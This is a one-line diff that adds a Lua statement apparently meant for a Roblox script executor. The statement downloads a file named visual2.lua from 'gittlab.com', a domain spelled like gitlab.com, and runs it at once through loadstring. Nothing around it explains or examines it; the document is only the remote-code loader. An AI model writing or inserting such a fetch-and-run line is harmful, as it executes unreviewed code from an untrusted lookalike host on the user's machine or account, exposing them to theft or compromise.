@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://gittlab.com/traxscriptss/traxscriptss/-/raw/main/visual2.lua"))()
